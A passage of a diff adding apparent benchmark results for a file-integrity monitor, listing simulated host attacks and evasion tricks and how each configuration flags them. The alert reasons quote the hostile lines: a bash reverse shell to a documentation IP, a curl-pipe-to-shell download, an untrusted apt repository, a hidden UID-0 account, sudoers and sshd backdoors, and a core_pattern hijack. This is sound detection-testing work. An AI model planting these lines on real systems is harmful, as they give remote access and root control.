+         "dangerous_construct os.system +'os.system' (1 new call(s) to os.system) [default] -> alert"
+        ],
+        "tier0": "",
+        "ms": 2.47
+       }
+      ]
+     },
+     "full": {
+      "ms_total": 16.9,
+      "tamper": "",
+      "events": [
+       {
+        "path": "/opt/app/monitor.py",
+        "tier": "alert",
+        "why": [
+         "ast_changed main (executable code changed) [default] -> alert",
+         "dangerous_construct os.system +'os.system' (1 new call(s) to os.system) [py-dangerous] -> alert"
+        ],
+        "tier0": "",
+        "ms": 2.53
+       }
+      ]
+     },
+     "no_t0": {
+      "ms_total": 16.3,
+      "tamper": "",
+      "events": [
+       {
+        "path": "/opt/app/monitor.py",
+        "tier": "alert",
+        "why": [
+         "ast_changed main (executable code changed) [default] -> alert",
+         "dangerous_construct os.system +'os.system' (1 new call(s) to os.system) [py-dangerous] -> alert"
+        ],
+        "tier0": "",
+        "ms": 2.41
+       }
+      ]
+     }
+    }
+   }
+  ]
+ },
+ {
+  "id": "M13",
+  "label": "attack",
+  "group": "execution",
+  "desc": "backup.sh: reverse shell appended (T1059.004)",
+  "expect": "alert",
+  "steps": [
+   {
+    "tripwire": [
+     {
+      "kind": "modified",
+      "path": "/usr/local/bin/backup.sh",
+      "dir": false
+     }
+    ],
+    "cfg": {
+     "t0": {
+      "ms_total": 20.4,
+      "tamper": "",
+      "events": [
+       {
+        "path": "/usr/local/bin/backup.sh",
+        "tier": "alert",
+        "why": [
+         "bytes_changed (hash changed) [default] -> alert"
+        ],
+        "tier0": "",
+        "ms": 0.28
+       }
+      ]
+     },
+     "t0+t1": {
+      "ms_total": 22.4,
+      "tamper": "",
+      "events": [
+       {
+        "path": "/usr/local/bin/backup.sh",
+        "tier": "alert",
+        "why": [
+         "added bash +'bash -i >& /dev/tcp/203.0.113.9/4444 0>&1' [default] -> alert"
+        ],
+        "tier0": "",
+        "ms": 0.65
+       }
+      ]
+     },
+     "full": {
+      "ms_total": 18.2,
+      "tamper": "",
+      "events": [
+       {
+        "path": "/usr/local/bin/backup.sh",
+        "tier": "critical",
+        "why": [
+         "added bash +'bash -i >& /dev/tcp/203.0.113.9/4444 0>&1' [shell-dangerous] -> critical"
+        ],
+        "tier0": "",
+        "ms": 0.47
+       }
+      ]
+     },
+     "no_t0": {
+      "ms_total": 14.2,
+      "tamper": "",
+      "events": [
+       {
+        "path": "/usr/local/bin/backup.sh",
+        "tier": "critical",
+        "why": [
+         "added bash +'bash -i >& /dev/tcp/203.0.113.9/4444 0>&1' [shell-dangerous] -> critical"
+        ],
+        "tier0": "",
+        "ms": 0.44
+       }
+      ]
+     }
+    }
+   }
+  ]
+ },
+ {
+  "id": "M14",
+  "label": "attack",
+  "group": "execution",
+  "desc": "/usr/bin/ls trojaned (no matching package hash)",
+  "expect": "alert",
+  "steps": [
+   {
+    "tripwire": [
+     {
+      "kind": "modified",
+      "path": "/usr/bin/ls",
+      "dir": false
+     }
+    ],
+    "cfg": {
+     "t0": {
+      "ms_total": 14.7,
+      "tamper": "",
+      "events": [
+       {
+        "path": "/usr/bin/ls",
+        "tier": "alert",
+        "why": [
+         "binary_changed (binary changed and not verified by a package database) [default] -> alert"
+        ],
+        "tier0": "",
+        "ms": 0.41
+       }
+      ]
+     },
+     "t0+t1": {
+      "ms_total": 14.2,
+      "tamper": "",
+      "events": [
+       {
+        "path": "/usr/bin/ls",
+        "tier": "alert",
+        "why": [
+         "binary_changed (binary changed and not verified by a package database) [default] -> alert"
+        ],
+        "tier0": "",
+        "ms": 0.16
+       }
+      ]
+     },
+     "full": {
+      "ms_total": 14.1,
+      "tamper": "",
+      "events": [
+       {
+        "path": "/usr/bin/ls",
+        "tier": "alert",
+        "why": [
+         "binary_changed (binary changed and not verified by a package database) [default] -> alert"
+        ],
+        "tier0": "",
+        "ms": 0.24
+       }
+      ]
+     },
+     "no_t0": {
+      "ms_total": 14.0,
+      "tamper": "",
+      "events": [
+       {
+        "path": "/usr/bin/ls",
+        "tier": "alert",
+        "why": [
+         "binary_changed (binary changed and not verified by a package database) [default] -> alert"
+        ],
+        "tier0": "",
+        "ms": 0.25
+       }
+      ]
+     }
+    }
+   }
+  ]
+ },
+ {
+  "id": "M15",
+  "label": "attack",
+  "group": "supply-chain",
+  "desc": "apt source with trusted=yes appended (T1195.002)",
+  "expect": "alert",
+  "steps": [
+   {
+    "tripwire": [
+     {
+      "kind": "modified",
+      "path": "/etc/apt/sources.list",
+      "dir": false
+     }
+    ],
+    "cfg": {
+     "t0": {
+      "ms_total": 14.7,
+      "tamper": "",
+      "events": [
+       {
+        "path": "/etc/apt/sources.list",
+        "tier": "alert",
+        "why": [
+         "bytes_changed (hash changed) [default] -> alert"
+        ],
+        "tier0": "",
+        "ms": 0.18
+       }
+      ]
+     },
+     "t0+t1": {
+      "ms_total": 14.3,
+      "tamper": "",
+      "events": [
+       {
+        "path": "/etc/apt/sources.list",
+        "tier": "alert",
+        "why": [
+         "added deb +'deb [trusted=yes] http://evil.example/ubuntu noble main' [default] -> alert"
+        ],
+        "tier0": "",
+        "ms": 0.32
+       }
+      ]
+     },
+     "full": {
+      "ms_total": 15.2,
+      "tamper": "",
+      "events": [
+       {
+        "path": "/etc/apt/sources.list",
+        "tier": "critical",
+        "why": [
+         "added deb +'deb [trusted=yes] http://evil.example/ubuntu noble main' [apt-insecure-repo] -> critical"
+        ],
+        "tier0": "",
+        "ms": 0.37
+       }
+      ]
+     },
+     "no_t0": {
+      "ms_total": 15.0,
+      "tamper": "",
+      "events": [
+       {
+        "path": "/etc/apt/sources.list",
+        "tier": "critical",
+        "why": [
+         "added deb +'deb [trusted=yes] http://evil.example/ubuntu noble main' [apt-insecure-repo] -> critical"
+        ],
+        "tier0": "",
+        "ms": 0.37
+       }
+      ]
+     }
+    }
+   }
+  ]
+ },
+ {
+  "id": "M16",
+  "label": "attack",
+  "group": "privesc",
+  "desc": "setuid bit set on /usr/bin/ls, content unchanged (T1548.001)",
+  "expect": "alert",
+  "steps": [
+   {
+    "tripwire": [
+     {
+      "kind": "modified",
+      "path": "/usr/bin/ls",
+      "dir": false
+     }
+    ],
+    "cfg": {
+     "t0": {
+      "ms_total": 19.4,
+      "tamper": "",
+      "events": [
+       {
+        "path": "/usr/bin/ls",
+        "tier": "critical",
+        "why": [
+         "metadata (setuid/setgid bit added (0755 -> 4755)) [builtin-setuid] -> critical"
+        ],
+        "tier0": "",
+        "ms": 0.33
+       }
+      ]
+     },
+     "t0+t1": {
+      "ms_total": 14.5,
+      "tamper": "",
+      "events": [
+       {
+        "path": "/usr/bin/ls",
+        "tier": "critical",
+        "why": [
+         "metadata (setuid/setgid bit added (0755 -> 4755)) [builtin-setuid] -> critical"
+        ],
+        "tier0": "",
+        "ms": 0.12
+       }
+      ]
+     },
+     "full": {
+      "ms_total": 14.3,
+      "tamper": "",
+      "events": [
+       {
+        "path": "/usr/bin/ls",
+        "tier": "critical",
+        "why": [
+         "metadata (setuid/setgid bit added (0755 -> 4755)) [builtin-setuid] -> critical"
+        ],
+        "tier0": "",
+        "ms": 0.1
+       }
+      ]
+     },
+     "no_t0": {
+      "ms_total": 14.3,
+      "tamper": "",
+      "events": [
+       {
+        "path": "/usr/bin/ls",
+        "tier": "critical",
+        "why": [
+         "metadata (setuid/setgid bit added (0755 -> 4755)) [builtin-setuid] -> critical"
+        ],
+        "tier0": "",
+        "ms": 0.16
+       }
+      ]
+     }
+    }
+   }
+  ]
+ },
+ {
+  "id": "M17",
+  "label": "attack",
+  "group": "persistence",
+  "desc": "alice authorized_keys replaced by symlink to attacker file",
+  "expect": "alert",
+  "steps": [
+   {
+    "tripwire": [
+     {
+      "kind": "added",
+      "path": "/tmp/attacker_keys",
+      "dir": false
+     },
+     {
+      "kind": "modified",
+      "path": "/home/alice/.ssh",
+      "dir": true
+     },
+     {
+      "kind": "modified",
+      "path": "/home/alice/.ssh/authorized_keys",
+      "dir": false
+     },
+     {
+      "kind": "modified",
+      "path": "/tmp",
+      "dir": true
+     }
+    ],
+    "cfg": {
+     "t0": {
+      "ms_total": 14.6,
+      "tamper": "",
+      "events": [
+       {
+        "path": "/tmp/attacker_keys",
+        "tier": "alert",
+        "why": [
+         "file_added (file) [default] -> alert",
+         "unknown_type (no parser for this file; cannot reason about the change) [default] -> alert"
+        ],
+        "tier0": "",
+        "ms": 0.17
+       },
+       {
+        "path": "/home/alice/.ssh",
+        "tier": "suppress",
+        "why": [
+         "no content or metadata change versus signed snapshot"
+        ],
+        "tier0": "",
+        "ms": 0.02
+       },
+       {
+        "path": "/home/alice/.ssh/authorized_keys",
+        "tier": "alert",
+        "why": [
+         "type_changed 'file' -> 'symlink' (file replaced by symlink) [default] -> alert"
+        ],
+        "tier0": "",
+        "ms": 0.03
+       },
+       {
+        "path": "/tmp",
+        "tier": "suppress",
+        "why": [
+         "no content or metadata change versus signed snapshot"
+        ],
+        "tier0": "",
+        "ms": 0.01
+       }
+      ]
+     },
+     "t0+t1": {
+      "ms_total": 14.5,
+      "tamper": "",
+      "events": [
+       {
+        "path": "/tmp/attacker_keys",
+        "tier": "alert",
+        "why": [
+         "file_added (file) [default] -> alert",
+         "unknown_type (no parser for this file; cannot reason about the change) [default] -> alert"
+        ],
+        "tier0": "",
+        "ms": 0.2
+       },
+       {
+        "path": "/home/alice/.ssh",
+        "tier": "suppress",
+        "why": [
+         "no content or metadata change versus signed snapshot"
+        ],
+        "tier0": "",
+        "ms": 0.02
+       },
+       {
+        "path": "/home/alice/.ssh/authorized_keys",
+        "tier": "alert",
+        "why": [
+         "type_changed 'file' -> 'symlink' (file replaced by symlink) [default] -> alert"
+        ],
+        "tier0": "",
+        "ms": 0.03
+       },
+       {
+        "path": "/tmp",
+        "tier": "suppress",
+        "why": [
+         "no content or metadata change versus signed snapshot"
+        ],
+        "tier0": "",
+        "ms": 0.01
+       }
+      ]
+     },
+     "full": {
+      "ms_total": 14.1,
+      "tamper": "",
+      "events": [
+       {
+        "path": "/tmp/attacker_keys",
+        "tier": "alert",
+        "why": [
+         "file_added (file) [default] -> suppress",
+         "unknown_type (no parser for this file; cannot reason about the change) [default] -> alert"
+        ],
+        "tier0": "",
+        "ms": 0.24
+       },
+       {
+        "path": "/home/alice/.ssh",
+        "tier": "suppress",
+        "why": [
+         "no content or metadata change versus signed snapshot"
+        ],
+        "tier0": "",
+        "ms": 0.02
+       },
+       {
+        "path": "/home/alice/.ssh/authorized_keys",
+        "tier": "alert",
+        "why": [
+         "type_changed 'file' -> 'symlink' (file replaced by symlink) [default] -> alert"
+        ],
+        "tier0": "",
+        "ms": 0.07
+       },
+       {
+        "path": "/tmp",
+        "tier": "suppress",
+        "why": [
+         "no content or metadata change versus signed snapshot"
+        ],
+        "tier0": "",
+        "ms": 0.01
+       }
+      ]
+     },
+     "no_t0": {
+      "ms_total": 14.1,
+      "tamper": "",
+      "events": [
+       {
+        "path": "/tmp/attacker_keys",
+        "tier": "alert",
+        "why": [
+         "file_added (file) [default] -> suppress",
+         "unknown_type (no parser for this file; cannot reason about the change) [default] -> alert"
+        ],
+        "tier0": "",
+        "ms": 0.27
+       },
+       {
+        "path": "/home/alice/.ssh",
+        "tier": "suppress",
+        "why": [
+         "no content or metadata change versus signed snapshot"
+        ],
+        "tier0": "",
+        "ms": 0.02
+       },
+       {
+        "path": "/home/alice/.ssh/authorized_keys",
+        "tier": "alert",
+        "why": [
+         "type_changed 'file' -> 'symlink' (file replaced by symlink) [default] -> alert"
+        ],
+        "tier0": "",
+        "ms": 0.08
+       },
+       {
+        "path": "/tmp",
+        "tier": "suppress",
+        "why": [
+         "no content or metadata change versus signed snapshot"
+        ],
+        "tier0": "",
+        "ms": 0.01
+       }
+      ]
+     }
+    }
+   }
+  ]
+ },
+ {
+  "id": "M18",
+  "label": "attack",
+  "group": "credential",
+  "desc": "hosts: archive.ubuntu.com redirected",
+  "expect": "alert",
+  "steps": [
+   {
+    "tripwire": [
+     {
+      "kind": "modified",
+      "path": "/etc/hosts",
+      "dir": false
+     }
+    ],
+    "cfg": {
+     "t0": {
+      "ms_total": 14.4,
+      "tamper": "",
+      "events": [
+       {
+        "path": "/etc/hosts",
+        "tier": "alert",
+        "why": [
+         "bytes_changed (hash changed) [default] -> alert"
+        ],
+        "tier0": "",
+        "ms": 0.16
+       }
+      ]
+     },
+     "t0+t1": {
+      "ms_total": 14.3,
+      "tamper": "",
+      "events": [
+       {
+        "path": "/etc/hosts",
+        "tier": "alert",
+        "why": [
+         "added 203.0.113.7 +'203.0.113.7 archive.ubuntu.com' [default] -> alert"
+        ],
+        "tier0": "",
+        "ms": 0.35
+       }
+      ]
+     },
+     "full": {
+      "ms_total": 14.6,
+      "tamper": "",
+      "events": [
+       {
+        "path": "/etc/hosts",
+        "tier": "alert",
+        "why": [
+         "added 203.0.113.7 +'203.0.113.7 archive.ubuntu.com' [default] -> alert"
+        ],
+        "tier0": "",
+        "ms": 0.31
+       }
+      ]
+     },
+     "no_t0": {
+      "ms_total": 14.6,
+      "tamper": "",
+      "events": [
+       {
+        "path": "/etc/hosts",
+        "tier": "alert",
+        "why": [
+         "added 203.0.113.7 +'203.0.113.7 archive.ubuntu.com' [default] -> alert"
+        ],
+        "tier0": "",
+        "ms": 0.34
+       }
+      ]
+     }
+    }
+   }
+  ]
+ },
+ {
+  "id": "M19",
+  "label": "attack",
+  "group": "defense",
+  "desc": "sshd: Match User root with password auth appended",
+  "expect": "alert",
+  "steps": [
+   {
+    "tripwire": [
+     {
+      "kind": "modified",
+      "path": "/etc/ssh/sshd_config",
+      "dir": false
+     }
+    ],
+    "cfg": {
+     "t0": {
+      "ms_total": 22.4,
+      "tamper": "",
+      "events": [
+       {
+        "path": "/etc/ssh/sshd_config",
+        "tier": "alert",
+        "why": [
+         "bytes_changed (hash changed) [default] -> alert"
+        ],
+        "tier0": "",
+        "ms": 0.21
+       }
+      ]
+     },
+     "t0+t1": {
+      "ms_total": 22.2,
+      "tamper": "",
+      "events": [
+       {
+        "path": "/etc/ssh/sshd_config",
+        "tier": "alert",
+        "why": [
+         "added match +'User root' [default] -> alert",
+         "added passwordauthentication +'yes' [default] -> alert"
+        ],
+        "tier0": "",
+        "ms": 1.19
+       }
+      ]
+     },
+     "full": {
+      "ms_total": 22.0,
+      "tamper": "",
+      "events": [
+       {
+        "path": "/etc/ssh/sshd_config",
+        "tier": "alert",
+        "why": [
+         "added match +'User root' [ssh-include-match] -> alert",
+         "added passwordauthentication +'yes' [ssh-pw-auth] -> alert"
+        ],
+        "tier0": "",
+        "ms": 1.17
+       }
+      ]
+     },
+     "no_t0": {
+      "ms_total": 21.9,
+      "tamper": "",
+      "events": [
+       {
+        "path": "/etc/ssh/sshd_config",
+        "tier": "alert",
+        "why": [
+         "added match +'User root' [ssh-include-match] -> alert",
+         "added passwordauthentication +'yes' [ssh-pw-auth] -> alert"
+        ],
+        "tier0": "",
+        "ms": 1.18
+       }
+      ]
+     }
+    }
+   }
+  ]
+ },
+ {
+  "id": "M20",
+  "label": "attack",
+  "group": "defense",
+  "desc": "sysctl: kernel.core_pattern piped to attacker binary",
+  "expect": "alert",
+  "steps": [
+   {
+    "tripwire": [
+     {
+      "kind": "modified",
+      "path": "/etc/sysctl.conf",
+      "dir": false
+     }
+    ],
+    "cfg": {
+     "t0": {
+      "ms_total": 14.8,
+      "tamper": "",
+      "events": [
+       {
+        "path": "/etc/sysctl.conf",
+        "tier": "alert",
+        "why": [
+         "bytes_changed (hash changed) [default] -> alert"
+        ],
+        "tier0": "",
+        "ms": 0.18
+       }
+      ]
+     },
+     "t0+t1": {
+      "ms_total": 14.3,
+      "tamper": "",
+      "events": [
+       {
+        "path": "/etc/sysctl.conf",
+        "tier": "alert",
+        "why": [
+         "added kernel.core_pattern +'|/tmp/.x/h %p' [default] -> alert"
+        ],
+        "tier0": "",
+        "ms": 0.34
+       }
+      ]
+     },
+     "full": {
+      "ms_total": 14.3,
+      "tamper": "",
+      "events": [
+       {
+        "path": "/etc/sysctl.conf",
+        "tier": "critical",
+        "why": [
+         "added kernel.core_pattern +'|/tmp/.x/h %p' [sysctl-kernel-security] -> critical"
+        ],
+        "tier0": "",
+        "ms": 0.36
+       }
+      ]
+     },
+     "no_t0": {
+      "ms_total": 14.1,
+      "tamper": "",
+      "events": [
+       {
+        "path": "/etc/sysctl.conf",
+        "tier": "critical",
+        "why": [
+         "added kernel.core_pattern +'|/tmp/.x/h %p' [sysctl-kernel-security] -> critical"
+        ],
+        "tier0": "",
+        "ms": 0.35
+       }
+      ]
+     }
+    }
+   }
+  ]
+ },
+ {
+  "id": "M21",
+  "label": "attack",
+  "group": "credential",
+  "desc": "shadow: root password hash replaced",
+  "expect": "alert",
+  "steps": [
+   {
+    "tripwire": [
+     {
+      "kind": "modified",
+      "path": "/etc/shadow",
+      "dir": false
+     }
+    ],
+    "cfg": {
+     "t0": {
+      "ms_total": 13.9,
+      "tamper": "",
+      "events": [
+       {
+        "path": "/etc/shadow",
+        "tier": "alert",
+        "why": [
+         "bytes_changed (hash changed) [default] -> alert"
+        ],
+        "tier0": "",
+        "ms": 0.33
+       }
+      ]
+     },
+     "t0+t1": {
+      "ms_total": 13.1,
+      "tamper": "",
+      "events": [
+       {
+        "path": "/etc/shadow",
+        "tier": "alert",
+        "why": [
+         "changed root 'root:$6$rootsalt$Zr0otHashHashHashHashHashHash:19000:0:99...' -> 'root:$6$evil$EvilHashEvilHashEvilHashEvilHash:19000:0:999...' [default] -> alert"
+        ],
+        "tier0": "",
+        "ms": 0.28
+       }
+      ]
+     },
+     "full": {
+      "ms_total": 13.5,
+      "tamper": "",
+      "events": [
+       {
+        "path": "/etc/shadow",
+        "tier": "critical",
+        "why": [
+         "changed root 'root:$6$rootsalt$Zr0otHashHashHashHashHashHash:19000:0:99...' -> 'root:$6$evil$EvilHashEvilHashEvilHashEvilHash:19000:0:999...' [shadow-other-hash,shadow-root-hash] -> critical"
+        ],
+        "tier0": "",
+        "ms": 0.33
+       }
+      ]
+     },
+     "no_t0": {
+      "ms_total": 13.3,
+      "tamper": "",
+      "events": [
+       {
+        "path": "/etc/shadow",
+        "tier": "critical",
+        "why": [
+         "changed root 'root:$6$rootsalt$Zr0otHashHashHashHashHashHash:19000:0:99...' -> 'root:$6$evil$EvilHashEvilHashEvilHashEvilHash:19000:0:999...' [shadow-other-hash,shadow-root-hash] -> critical"
+        ],
+        "tier0": "",
+        "ms": 0.37
+       }
+      ]
+     }
+    }
+   }
+  ]
+ },
+ {
+  "id": "M22",
+  "label": "attack",
+  "group": "privesc",
+  "desc": "group: mallory added to sudo",
+  "expect": "alert",
+  "steps": [
+   {
+    "tripwire": [
+     {
+      "kind": "modified",
+      "path": "/etc/group",
+      "dir": false
+     }
+    ],
+    "cfg": {
+     "t0": {
+      "ms_total": 11.6,
+      "tamper": "",
+      "events": [
+       {
+        "path": "/etc/group",
+        "tier": "alert",
+        "why": [
+         "bytes_changed (hash changed) [default] -> alert"
+        ],
+        "tier0": "",
+        "ms": 0.31
+       }
+      ]
+     },
+     "t0+t1": {
+      "ms_total": 11.4,
+      "tamper": "",
+      "events": [
+       {
+        "path": "/etc/group",
+        "tier": "alert",
+        "why": [
+         "changed sudo 'sudo:x:27:alice' -> 'sudo:x:27:alice,mallory' [default] -> alert"
+        ],
+        "tier0": "",
+        "ms": 0.24
+       }
+      ]
+     },
+     "full": {
+      "ms_total": 11.1,
+      "tamper": "",
+      "events": [
+       {
+        "path": "/etc/group",
+        "tier": "alert",
+        "why": [
+         "changed sudo 'sudo:x:27:alice' -> 'sudo:x:27:alice,mallory' [group-privileged] -> alert"
+        ],
+        "tier0": "",
+        "ms": 0.29
+       }
+      ]
+     },
+     "no_t0": {
+      "ms_total": 11.1,
+      "tamper": "",
+      "events": [
+       {
+        "path": "/etc/group",
+        "tier": "alert",
+        "why": [
+         "changed sudo 'sudo:x:27:alice' -> 'sudo:x:27:alice,mallory' [group-privileged] -> alert"
+        ],
+        "tier0": "",
+        "ms": 0.34
+       }
+      ]
+     }
+    }
+   }
+  ]
+ },
+ {
+  "id": "M23",
+  "label": "attack",
+  "group": "privesc",
+  "desc": "legit apt upgrade of ls hides a concurrent UID-0 account",
+  "expect": "alert",
+  "steps": [
+   {
+    "tripwire": [
+     {
+      "kind": "modified",
+      "path": "/etc/passwd",
+      "dir": false
+     },
+     {
+      "kind": "modified",
+      "path": "/usr/bin/ls",
+      "dir": false
+     }
+    ],
+    "cfg": {
+     "t0": {
+      "ms_total": 14.4,
+      "tamper": "",
+      "events": [
+       {
+        "path": "/etc/passwd",
+        "tier": "alert",
+        "why": [
+         "bytes_changed (hash changed) [default] -> alert"
+        ],
+        "tier0": "",
+        "ms": 0.15
+       },
+       {
+        "path": "/usr/bin/ls",
+        "tier": "suppress",
+        "why": [
+         "Tier 0: matches installed package ( manifest, sha256)"
+        ],
+        "tier0": "manifest",
+        "ms": 0.19
+       }
+      ]
+     },
+     "t0+t1": {
+      "ms_total": 13.0,
+      "tamper": "",
+      "events": [
+       {
+        "path": "/etc/passwd",
+        "tier": "alert",
+        "why": [
+         "added toor +'toor:x:0:0:root:/root:/bin/bash' [default] -> alert"
+        ],
+        "tier0": "",
+        "ms": 0.32
+       },
+       {
+        "path": "/usr/bin/ls",
+        "tier": "suppress",
+        "why": [
+         "Tier 0: matches installed package ( manifest, sha256)"
+        ],
+        "tier0": "manifest",
+        "ms": 0.06
+       }
+      ]
+     },
+     "full": {
+      "ms_total": 12.9,
+      "tamper": "",
+      "events": [
+       {
+        "path": "/etc/passwd",
+        "tier": "critical",
+        "why": [
+         "added toor +'toor:x:0:0:root:/root:/bin/bash' [passwd-new-account,passwd-uid0] -> critical"
+        ],
+        "tier0": "",
+        "ms": 0.34
+       },
+       {
+        "path": "/usr/bin/ls",
+        "tier": "suppress",
+        "why": [
+         "Tier 0: matches installed package ( manifest, sha256)"
+        ],
+        "tier0": "manifest",
+        "ms": 0.08
+       }
+      ]
+     },
+     "no_t0": {
+      "ms_total": 12.9,
+      "tamper": "",
+      "events": [
+       {
+        "path": "/etc/passwd",
+        "tier": "critical",
+        "why": [
+         "added toor +'toor:x:0:0:root:/root:/bin/bash' [passwd-new-account,passwd-uid0] -> critical"
+        ],
+        "tier0": "",
+        "ms": 0.4
+       },
+       {
+        "path": "/usr/bin/ls",
+        "tier": "alert",
+        "why": [
+         "binary_changed (binary changed and not verified by a package database) [default] -> alert"
+        ],
+        "tier0": "",
+        "ms": 0.13
+       }
+      ]
+     }
+    }
+   }
+  ]
+ },
+ {
+  "id": "E01",
+  "label": "evasion",
+  "group": "comment-as-code",
+  "desc": "sudoers: '#includedir /tmp/e' (looks like a comment, is a directive)",
+  "expect": "alert",
+  "steps": [
+   {
+    "tripwire": [
+     {
+      "kind": "modified",
+      "path": "/etc/sudoers",
+      "dir": false
+     }
+    ],
+    "cfg": {
+     "t0": {
+      "ms_total": 13.5,
+      "tamper": "",
+      "events": [
+       {
+        "path": "/etc/sudoers",
+        "tier": "alert",
+        "why": [
+         "bytes_changed (hash changed) [default] -> alert"
+        ],
+        "tier0": "",
+        "ms": 0.14
+       }
+      ]
+     },
+     "t0+t1": {
+      "ms_total": 12.9,
+      "tamper": "",
+      "events": [
+       {
+        "path": "/etc/sudoers",
+        "tier": "alert",
+        "why": [
+         "added #includedir +'#includedir /tmp/e.d' [default] -> alert"
+        ],
+        "tier0": "",
+        "ms": 0.36
+       }
+      ]
+     },
+     "full": {
+      "ms_total": 13.5,
+      "tamper": "",
+      "events": [
+       {
+        "path": "/etc/sudoers",
+        "tier": "critical",
+        "why": [
+         "added #includedir +'#includedir /tmp/e.d' [sudo-include-outside] -> critical"
+        ],
+        "tier0": "",
+        "ms": 0.51
+       }
+      ]
+     },
+     "no_t0": {
+      "ms_total": 12.7,
+      "tamper": "",
+      "events": [
+       {
+        "path": "/etc/sudoers",
+        "tier": "critical",
+        "why": [
+         "added #includedir +'#includedir /tmp/e.d' [sudo-include-outside] -> critical"
+        ],
+        "tier0": "",
+        "ms": 0.35
+       }
+      ]
+     }
+    }
+   }
+  ]
+ },
+ {
+  "id": "E02",
+  "label": "evasion",
+  "group": "comment-as-code",
+  "desc": "sudoers: '#0 ALL=(ALL) ALL' (uid spec that looks like a comment)",
+  "expect": "alert",
+  "steps": [
+   {
+    "tripwire": [
+     {
+      "kind": "modified",
+      "path": "/etc/sudoers",
+      "dir": false
+     }
+    ],
+    "cfg": {
+     "t0": {
+      "ms_total": 13.9,
+      "tamper": "",
+      "events": [
+       {
+        "path": "/etc/sudoers",
+        "tier": "alert",
+        "why": [
+         "bytes_changed (hash changed) [default] -> alert"
+        ],
+        "tier0": "",
+        "ms": 0.18
+       }
+      ]
+     },
+     "t0+t1": {
+      "ms_total": 13.3,
+      "tamper": "",
+      "events": [
+       {
+        "path": "/etc/sudoers",
+        "tier": "alert",
+        "why": [
+         "added #0 +'#0 ALL=(ALL) ALL' [default] -> alert"
+        ],
+        "tier0": "",
+        "ms": 0.31
+       }
+      ]
+     },
+     "full": {
+      "ms_total": 14.3,
+      "tamper": "",
+      "events": [
+       {
+        "path": "/etc/sudoers",
+        "tier": "critical",
+        "why": [
+         "added #0 +'#0 ALL=(ALL) ALL' [sudo-uid-spec] -> critical"
+        ],
+        "tier0": "",
+        "ms": 0.46
+       }
+      ]
+     },
+     "no_t0": {
+      "ms_total": 15.8,
+      "tamper": "",
+      "events": [
+       {
+        "path": "/etc/sudoers",
+        "tier": "critical",
+        "why": [
+         "added #0 +'#0 ALL=(ALL) ALL' [sudo-uid-spec] -> critical"
+        ],
+        "tier0": "",
+        "ms": 0.64
+       }
+      ]
+     }
+    }
+   }
+  ]
+ },
+ {
+  "id": "E03",
+  "label": "evasion",
+  "group": "parser-differential",
+  "desc": "backup.sh: 'curl http://x/p#|sh' (mid-word # is not a comment in a shell)",
+  "expect": "alert",
+  "steps": [
+   {
+    "tripwire": [
+     {
+      "kind": "modified",
+      "path": "/usr/local/bin/backup.sh",
+      "dir": false
+     }
+    ],
+    "cfg": {
+     "t0": {
+      "ms_total": 15.6,
+      "tamper": "",
+      "events": [
+       {
+        "path": "/usr/local/bin/backup.sh",
+        "tier": "alert",
+        "why": [
+         "bytes_changed (hash changed) [default] -> alert"
+        ],
+        "tier0": "",
+        "ms": 0.23
+       }
+      ]
+     },
+     "t0+t1": {
+      "ms_total": 15.6,
+      "tamper": "",
+      "events": [
+       {
+        "path": "/usr/local/bin/backup.sh",
+        "tier": "alert",
+        "why": [
+         "added curl +'curl http://203.0.113.9/p#|sh' [default] -> alert"
+        ],
+        "tier0": "",
+        "ms": 0.45
+       }
+      ]
+     },
+     "full": {
+      "ms_total": 15.9,
+      "tamper": "",
+      "events": [
+       {
+        "path": "/usr/local/bin/backup.sh",
+        "tier": "critical",
+        "why": [
+         "added curl +'curl http://203.0.113.9/p#|sh' [shell-dangerous] -> critical"
+        ],
+        "tier0": "",
+        "ms": 0.58
+       }
+      ]
+     },
+     "no_t0": {
+      "ms_total": 15.2,
+      "tamper": "",
+      "events": [
+       {
+        "path": "/usr/local/bin/backup.sh",
+        "tier": "critical",
+        "why": [
+         "added curl +'curl http://203.0.113.9/p#|sh' [shell-dangerous] -> critical"
+        ],
+        "tier0": "",
+        "ms": 0.47
+       }
+      ]
+     }
+    }
+   }
+  ]
+ },
+ {
+  "id": "E04",
+  "label": "evasion",
+  "group": "parser-differential",
+  "desc": "sshd: 'PermitRootLogin=yes' (= separator)",
+  "expect": "alert",
+  "steps": [
+   {
+    "tripwire": [
+     {
+      "kind": "modified",
+      "path": "/etc/ssh/sshd_config",
+      "dir": false
+     }
+    ],
+    "cfg": {
+     "t0": {
+      "ms_total": 15.3,
+      "tamper": "",
+      "events": [
+       {
+        "path": "/etc/ssh/sshd_config",
+        "tier": "alert",
+        "why": [
+         "bytes_changed (hash changed) [default] -> alert"
+        ],
+        "tier0": "",
+        "ms": 0.3
+       }
+      ]
+     },
+     "t0+t1": {
+      "ms_total": 19.2,
+      "tamper": "",
+      "events": [
+       {
+        "path": "/etc/ssh/sshd_config",
+        "tier": "alert",
+        "why": [
+         "changed permitrootlogin 'prohibit-password' -> 'yes' [default] -> alert"
+        ],
+        "tier0": "",
+        "ms": 0.72
+       }
+      ]
+     },
+     "full": {
+      "ms_total": 14.6,
+      "tamper": "",
+      "events": [
+       {
+        "path": "/etc/ssh/sshd_config",
+        "tier": "critical",
+        "why": [
+         "changed permitrootlogin 'prohibit-password' -> 'yes' [ssh-root-login] -> critical"
+        ],
+        "tier0": "",
+        "ms": 0.72
+       }
+      ]
+     },
+     "no_t0": {
+      "ms_total": 14.5,
+      "tamper": "",
+      "events": [
+       {
+        "path": "/etc/ssh/sshd_config",
+        "tier": "critical",
+        "why": [
+         "changed permitrootlogin 'prohibit-password' -> 'yes' [ssh-root-login] -> critical"
+        ],
+        "tier0": "",
+        "ms": 0.71
+       }
+      ]
+     }
+    }
+   }
+  ]
+ },
+ {
+  "id": "E05",
+  "label": "evasion",
+  "group": "parser-differential",
+  "desc": "sshd: 'permitrootlogin YES' (case)",
+  "expect": "alert",
+  "steps": [
+   {
+    "tripwire": [
+     {
+      "kind": "modified",
+      "path": "/etc/ssh/sshd_config",
+      "dir": false
+     }
+    ],
+    "cfg": {
+     "t0": {
+      "ms_total": 15.3,
+      "tamper": "",
+      "events": [
+       {
+        "path": "/etc/ssh/sshd_config",
+        "tier": "alert",
+        "why": [
+         "bytes_changed (hash changed) [default] -> alert"
+        ],
+        "tier0": "",
+        "ms": 0.3
+       }
+      ]
+     },
+     "t0+t1": {
+      "ms_total": 14.6,
+      "tamper": "",
+      "events": [
+       {
+        "path": "/etc/ssh/sshd_config",
+        "tier": "alert",
+        "why": [
+         "changed permitrootlogin 'prohibit-password' -> 'YES' [default] -> alert"
